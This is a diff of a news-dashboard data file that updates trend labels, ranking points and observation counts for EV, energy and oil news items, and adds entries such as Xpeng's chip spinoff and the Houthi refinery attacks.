-      "label": "surge",
+      "label": "decay",
       "points": [
-       40,
        40,
        34,
        40,
        41,
        40,
        42,
-       34
+       34,
+       42
       ],
-      "observations": 15,
+      "observations": 16,
       "first_seen": 1797503855
      },
      "resonance": {
@@ -5937,18 +6423,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "decay",
       "points": [
-       41,
        41,
        35,
        41,
        42,
        41,
        43,
-       35
+       35,
+       43
       ],
-      "observations": 18,
+      "observations": 19,
       "first_seen": 1797444224
      },
      "resonance": {
@@ -5998,16 +6484,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "decay",
       "points": [
-       42,
        42,
        36,
        42,
        43,
        42,
        44,
-       36
+       36,
+       44
       ],
       "observations": 24,
       "first_seen": 1797363397
@@ -6059,16 +6545,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "decay",
       "points": [
-       43,
        43,
        37,
        43,
        44,
        43,
        45,
-       37
+       37,
+       45
       ],
       "observations": 24,
       "first_seen": 1797353838
@@ -6128,11 +6614,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       1,
        1
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -6182,11 +6669,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       2,
        2
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -6236,11 +6724,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       3,
        3
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -6290,11 +6779,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       4,
        4
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -6344,11 +6834,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       5,
        5
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -6398,11 +6889,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       6,
        6
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -6463,7 +6955,7 @@ window.DATA = {
        7,
        7
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -6524,7 +7016,7 @@ window.DATA = {
        8,
        8
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -6585,7 +7077,7 @@ window.DATA = {
        9,
        9
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -6647,7 +7139,7 @@ window.DATA = {
        10,
        10
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -6708,7 +7200,7 @@ window.DATA = {
        11,
        11
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -6769,7 +7261,7 @@ window.DATA = {
        12,
        12
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797477985
      },
      "resonance": {
@@ -6830,7 +7322,7 @@ window.DATA = {
        13,
        13
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797477985
      },
      "resonance": {
@@ -6891,7 +7383,7 @@ window.DATA = {
        14,
        14
       ],
-      "observations": 18,
+      "observations": 19,
       "first_seen": 1797444224
      },
      "resonance": {
@@ -6952,7 +7444,7 @@ window.DATA = {
        15,
        15
       ],
-      "observations": 20,
+      "observations": 21,
       "first_seen": 1797421620
      },
      "resonance": {
@@ -7098,6 +7590,114 @@ window.DATA = {
    "total": 5,
    "items": [
     {
+     "title": "Xpeng surges 13% in Hong Kong amid report of Turing chip unit spinoff",
+     "url": "https://cnevpost.com/2026/12/21/xpeng-surges-hk-report-turing-chip-unit-spinoff",
+     "time": "12-21 11:31",
+     "ts": 1797823908,
+     "summary": "A media report earlier said Xpeng is spinning off its Turing chip business and plans to bring in external financing. Read the full article on CnEVPost.",
+     "source": "CnEVPost",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "1f2db616fcb8",
+     "keywords_zh": [
+      "汽车 / 新能源车"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:1f2db616fcb8",
+     "cluster_size": 1,
+     "sources": [
+      "CnEVPost"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "CnEVPost",
+       "title": "Xpeng surges 13% in Hong Kong amid report of Turing chip unit spinoff",
+       "url": "https://cnevpost.com/2026/12/21/xpeng-surges-hk-report-turing-chip-unit-spinoff"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       1
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "JAC shares fall over 3% after sharp drop at open on recall of over 25,000 Maextro vehicles",
+     "url": "https://cnevpost.com/2026/12/21/jac-shares-fall-recall-maextro-vehicles",
+     "time": "12-21 11:07",
+     "ts": 1797822434,
+     "summary": "JAC fell more than 7% at Monday's open after a weekend regulatory investigation confirmed a design defect in the brake pedal bracket of Maextro models. Read the full article on CnEVPost.",
+     "source": "CnEVPost",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "e0ac1ad590cf",
+     "keywords_zh": [
+      "汽车 / 新能源车"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:e0ac1ad590cf",
+     "cluster_size": 1,
+     "sources": [
+      "CnEVPost"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "CnEVPost",
+       "title": "JAC shares fall over 3% after sharp drop at open on recall of over 25,000 Maextro vehicles",
+       "url": "https://cnevpost.com/2026/12/21/jac-shares-fall-recall-maextro-vehicles"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       2
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
      "title": "Zeekr sets January 8 launch for 2027 001, following Nio's new ET5T roll-out",
      "url": "https://cnevpost.com/2026/12/21/zeekr-sets-jan-8-launch-2027-001",
      "time": "12-21 10:26",
@@ -7132,11 +7732,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       1
+       1,
+       3
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -7186,11 +7787,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       2
+       2,
+       4
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -7240,11 +7842,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       3
+       3,
+       5
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -7294,11 +7897,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       4
+       4,
+       6
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -7348,11 +7952,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       5
+       5,
+       7
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -7402,16 +8007,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "surge",
       "points": [
-       6
+       49,
+       8
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
       "confirmed": false,
-      "source_count": 1,
+      "source_count": 2,
       "languages": [
        "en"
       ],
@@ -7456,11 +8062,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       7
+       7,
+       9
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -7510,12 +8117,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
-       8
+       8,
+       10
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
      "resonance": {
@@ -7565,67 +8173,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        2,
-       9
+       9,
+       11
       ],
-      "observations": 2,
-      "first_seen": 1797773346
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 2
-     }
-    },
-    {
-     "title": "Nio CEO says new ET5T pre-orders hit record high for main brand, explains single-motor shift",
-     "url": "https://cnevpost.com/2026/12/20/nio-new-et5t-pre-orders-record-high-for-main-brand",
-     "time": "12-20 20:10",
-     "ts": 1797768653,
-     "summary": "William Li said that while Nio still does not disclose specific order figures, pre-orders for the all-new ET5T following its launch have exceeded expectations. Read the full article on CnEVPost.",
-     "source": "CnEVPost",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "8b160a916731",
-     "keywords_zh": [
-      "汽车 / 新能源车"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:8b160a916731",
-     "cluster_size": 1,
-     "sources": [
-      "CnEVPost"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "CnEVPost",
-       "title": "Nio CEO says new ET5T pre-orders hit record high for main brand, explains single-motor shift",
-       "url": "https://cnevpost.com/2026/12/20/nio-new-et5t-pre-orders-record-high-for-main-brand"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       3,
-       10
-      ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
      "resonance": {
@@ -7675,14 +8229,15 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
        1,
        4,
-       11
+       11,
+       12
       ],
-      "observations": 4,
+      "observations": 5,
       "first_seen": 1797743570
      },
      "resonance": {
@@ -7732,73 +8287,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        2,
        2,
        5,
-       12
-      ],
-      "observations": 4,
-      "first_seen": 1797743570
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 4
-     }
-    },
-    {
-     "title": "Nio launches all-new ET5T, seeking its next growth driver after third-gen ES8's success",
-     "url": "https://cnevpost.com/2026/12/19/nio-launches-all-new-et5t",
-     "time": "12-19 23:07",
-     "ts": 1797692822,
-     "summary": "The Nio brand has rolled out its first single-motor model, lowering the ET5T's starting price including the battery by 6.44% to 278,800 yuan ($41,600). Read the full article on CnEVPost.",
-     "source": "CnEVPost",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "b04421eb529d",
-     "keywords_zh": [
-      "产品发布"
-     ],
-     "event_type": "产品发布",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:b04421eb529d",
-     "cluster_size": 1,
-     "sources": [
-      "CnEVPost"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "CnEVPost",
-       "title": "Nio launches all-new ET5T, seeking its next growth driver after third-gen ES8's success",
-       "url": "https://cnevpost.com/2026/12/19/nio-launches-all-new-et5t"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       3,
-       5,
-       5,
-       8,
+       12,
        13
       ],
       "observations": 5,
-      "first_seen": 1797732695
+      "first_seen": 1797743570
      },
      "resonance": {
       "confirmed": false,
@@ -7847,15 +8345,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        5,
        7,
        7,
        10,
+       14,
        14
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -7905,16 +8404,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
        6,
        8,
        8,
        11,
+       15,
        15
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -7966,16 +8466,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       6,
        8,
        9,
        12,
        12,
        12,
        14,
+       16,
        16
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -8027,16 +8527,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       8,
        10,
        11,
        13,
        13,
        13,
        15,
+       17,
        17
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -8088,16 +8588,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       10,
        12,
        13,
        15,
        15,
        15,
        17,
+       18,
        18
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -8149,16 +8649,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       14,
        16,
        17,
        18,
        18,
        18,
        18,
+       19,
        19
       ],
-      "observations": 11,
+      "observations": 12,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -8216,10 +8716,10 @@ window.DATA = {
        19,
        19,
        19,
-       19,
+       20,
        20
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -8277,10 +8777,10 @@ window.DATA = {
        20,
        20,
        20,
-       20,
+       21,
        21
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -8338,10 +8838,10 @@ window.DATA = {
        21,
        21,
        21,
-       21,
+       22,
        22
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -8399,10 +8899,10 @@ window.DATA = {
        22,
        22,
        22,
-       22,
+       23,
        23
       ],
-      "observations": 17,
+      "observations": 18,
       "first_seen": 1797477985
      },
      "resonance": {
@@ -8455,9 +8955,10 @@ window.DATA = {
       "label": "surge",
       "points": [
        79,
+       79,
        24
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797773346
      },
      "resonance": {
@@ -8515,10 +9016,10 @@ window.DATA = {
        23,
        23,
        23,
-       23,
+       25,
        25
       ],
-      "observations": 14,
+      "observations": 15,
       "first_seen": 1797517596
      },
      "resonance": {
@@ -8576,10 +9077,10 @@ window.DATA = {
        24,
        24,
        24,
-       24,
+       26,
        26
       ],
-      "observations": 19,
+      "observations": 20,
       "first_seen": 1797432967
      },
      "resonance": {
@@ -8637,10 +9138,10 @@ window.DATA = {
        25,
        25,
        25,
-       25,
+       27,
        27
       ],
-      "observations": 19,
+      "observations": 20,
       "first_seen": 1797432967
      },
      "resonance": {
@@ -8690,7 +9191,7 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "zombie",
+      "label": "steady",
       "points": [
        26,
        26,
@@ -8698,7 +9199,7 @@ window.DATA = {
        26,
        26,
        26,
-       26,
+       28,
        28
       ],
       "observations": 24,
@@ -8706,7 +9207,7 @@ window.DATA = {
      },
      "resonance": {
       "confirmed": false,
-      "source_count": 2,
+      "source_count": 1,
       "languages": [
        "en"
       ],
@@ -8760,7 +9261,7 @@ window.DATA = {
        27,
        27,
        27,
-       27,
+       29,
        29
       ],
       "observations": 24,
@@ -8768,7 +9269,7 @@ window.DATA = {
      },
      "resonance": {
       "confirmed": false,
-      "source_count": 2,
+      "source_count": 1,
       "languages": [
        "en"
       ],
@@ -8821,7 +9322,7 @@ window.DATA = {
        28,
        28,
        28,
-       28,
+       30,
        30
       ],
       "observations": 24,
@@ -8847,6 +9348,114 @@ window.DATA = {
    "accent": "#84cc16",
    "total": 9,
    "items": [
+    {
+     "title": "Oil Prices Rise as Houthis Target Saudi Refineries Again",
+     "url": "https://oilprice.com/Latest-Energy-News/World-News/Oil-Prices-Rise-as-Houthis-Target-Saudi-Refineries-Again.html",
+     "time": "12-21 13:45",
+     "ts": 1797831900,
+     "summary": "Crude oil prices started the week with gains today, following reports on Friday of fresh Houthi attacks on Saudi targets including two Saudi oil refineries, two power stations, and a natural gas plant. At the time of writing, Brent crude wa",
+     "source": "OilPrice",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "9af9af2d6b3e",
+     "keywords_zh": [
+      "涨价"
+     ],
+     "event_type": "涨价",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:9af9af2d6b3e",
+     "cluster_size": 1,
+     "sources": [
+      "OilPrice"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "OilPrice",
+       "title": "Oil Prices Rise as Houthis Target Saudi Refineries Again",
+       "url": "https://oilprice.com/Latest-Energy-News/World-News/Oil-Prices-Rise-as-Houthis-Target-Saudi-Refineries-Again.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       1
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Sungrow brings the world to China",
+     "url": "https://www.pv-magazine.com/2026/12/21/sungrow-brings-the-world-to-china",
+     "time": "12-21 13:00",
+     "ts": 1797829200,
+     "summary": "One of the first things Sungrow guests saw at the manufacturer’s November summit in Hefei, China, was a 400 kW diesel genset. This was not a mistake, but the big reveal would come later. More than 1,200 guests from 80 countries made the tri",
+     "source": "pv magazine",
+     "agenda_layer": "industry",
+     "language": "en",
+     "id": "88012fb6fab1",
+     "keywords_zh": [
+      "能源 / 新能源"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:88012fb6fab1",
+     "cluster_size": 1,
+     "sources": [
+      "pv magazine"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "industry"
+     ],
+     "cluster_urls": [
+      {
+       "source": "pv magazine",
+       "title": "Sungrow brings the world to China",
+       "url": "https://www.pv-magazine.com/2026/12/21/sungrow-brings-the-world-to-china"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       2
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "industry"
+      ],
+      "time_windows": 1
+     }
+    },
     {
      "title": "Oil Exports through Hormuz Have Rebounded, At A Cost",
      "url": "https://oilprice.com/Energy/Crude-Oil/Oil-Exports-through-Hormuz-Have-Rebounded-At-A-Cost.html",
@@ -8882,11 +9491,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       1
+       1,
+       3
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -8936,11 +9546,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       2
+       2,
+       4
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -8990,11 +9601,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       3
+       3,
+       5
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -9044,11 +9656,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       4
+       4,
+       6
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -9098,11 +9711,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       5
+       5,
+       7
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -9152,11 +9766,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       6
+       6,
+       8
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -9206,11 +9821,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       7
+       7,
+       9
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -9260,14 +9876,15 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
        1,
        1,
-       8
+       8,
+       10
       ],
-      "observations": 4,
+      "observations": 5,
       "first_seen": 1797743570
      },
      "resonance": {
@@ -9317,14 +9934,15 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        2,
        2,
        2,
-       9
+       9,
+       11
       ],
-      "observations": 4,
+      "observations": 5,
       "first_seen": 1797743570
      },
      "resonance": {
@@ -9374,15 +9992,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
        3,
        3,
        3,
-       10
+       10,
+       12
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -9432,73 +10051,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        2,
        4,
        4,
        4,
-       11
+       11,
+       13
       ],
-      "observations": 5,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 4
-     }
-    },
-    {
-     "title": "The AI Boom Is Fueling a New Copper Rush in Latin America",
-     "url": "https://oilprice.com/Energy/Energy-General/The-AI-Boom-Is-Fueling-a-New-Copper-Rush-in-Latin-America.html",
-     "time": "12-20 06:00",
-     "ts": 1797717600,
-     "summary": "Latin America’s copper reserves have attracted significant international investment in recent years as mining companies have raced to supply more copper to support the global green transition. Now, as the demand from data centre developers ",
-     "source": "OilPrice",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "c835cf453b76",
-     "keywords_zh": [
-      "人工智能"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:c835cf453b76",
-     "cluster_size": 1,
-     "sources": [
-      "OilPrice"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "OilPrice",
-       "title": "The AI Boom Is Fueling a New Copper Rush in Latin America",
-       "url": "https://oilprice.com/Energy/Energy-General/The-AI-Boom-Is-Fueling-a-New-Copper-Rush-in-Latin-America.html"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       3,
-       5,
-       5,
-       5,
-       12
-      ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -9556,9 +10118,10 @@ window.DATA = {
        12,
        12,
        12,
-       13
+       13,
+       14
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -9616,9 +10179,10 @@ window.DATA = {
        13,
        13,
        13,
-       14
+       14,
+       15
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -9676,9 +10240,10 @@ window.DATA = {
        14,
        14,
        14,
-       15
+       15,
+       16
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -9736,9 +10301,10 @@ window.DATA = {
        15,
        15,
        15,
-       16
+       16,
+       17
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -9796,69 +10362,10 @@ window.DATA = {
        16,
        16,
        16,
-       17
-      ],
-      "observations": 7,
-      "first_seen": 1797673251
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "industry"
-      ],
-      "time_windows": 6
-     }
-    },
-    {
-     "title": "Celloraa Energy plans $325 million solar manufacturing investment in India",
-     "url": "https://www.pv-magazine.com/2026/12/19/celloraa-energy-commits-inr-3000-crore-to-solar-manufacturing-in-gujarat",
-     "time": "12-19 14:30",
-     "ts": 1797661800,
-     "summary": "Celloraa Energy plans to invest more than $325 million in solar cell, ingot and wafer manufacturing in Gujarat. Its 1.2 GW TOPCon solar cell facility in Surat is expected to be commissioned by the end of 2027. The post Celloraa Energy plans",
-     "source": "pv magazine",
-     "agenda_layer": "industry",
-     "language": "en",
-     "id": "e4f3ca8f6be4",
-     "keywords_zh": [
-      "能源 / 新能源"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:e4f3ca8f6be4",
-     "cluster_size": 1,
-     "sources": [
-      "pv magazine"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "industry"
-     ],
-     "cluster_urls": [
-      {
-       "source": "pv magazine",
-       "title": "Celloraa Energy plans $325 million solar manufacturing investment in India",
-       "url": "https://www.pv-magazine.com/2026/12/19/celloraa-energy-commits-inr-3000-crore-to-solar-manufacturing-in-gujarat"
-      }
-     ],
-     "trajectory": {
-      "label": "steady",
-      "points": [
-       6,
-       6,
-       16,
-       17,
-       17,
        17,
        18
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -9910,7 +10417,7 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       14,
+       19,
        19,
        19,
        19,
@@ -9919,7 +10426,7 @@ window.DATA = {
        19,
        19
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -9971,7 +10478,7 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       15,
+       20,
        20,
        20,
        20,
@@ -9980,7 +10487,7 @@ window.DATA = {
        20,
        20
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -10032,7 +10539,7 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       17,
+       21,
        21,
        21,
        21,
@@ -10041,7 +10548,7 @@ window.DATA = {
        21,
        21
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -10093,7 +10600,7 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       19,
+       22,
        22,
        22,
        22,
@@ -10102,7 +10609,7 @@ window.DATA = {
        22,
        22
       ],
-      "observations": 8,
+      "observations": 9,
       "first_seen": 1797657763
      },
      "resonance": {
@@ -10154,7 +10661,7 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       20,
+       23,
        23,
        23,
        23,
@@ -10163,7 +10670,7 @@ window.DATA = {
        23,
        23
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -10224,7 +10731,7 @@ window.DATA = {
        24,
        24
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -10285,7 +10792,7 @@ window.DATA = {
        25,
        25
       ],
-      "observations": 11,
+      "observations": 12,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -10346,7 +10853,7 @@ window.DATA = {
        26,
        26
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -10407,7 +10914,7 @@ window.DATA = {
        27,
        27
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -10468,7 +10975,7 @@ window.DATA = {
        28,
        28
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -10529,7 +11036,7 @@ window.DATA = {
        29,
        29
       ],
-      "observations": 11,
+      "observations": 12,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -10590,7 +11097,7 @@ window.DATA = {
        30,
        30
       ],
-      "observations": 11,
+      "observations": 12,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -10651,7 +11158,7 @@ window.DATA = {
        31,
        31
       ],
-      "observations": 11,
+      "observations": 12,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -10712,7 +11219,7 @@ window.DATA = {
        32,
        32
       ],
-      "observations": 11,
+      "observations": 12,
       "first_seen": 1797588349
      },
      "resonance": {
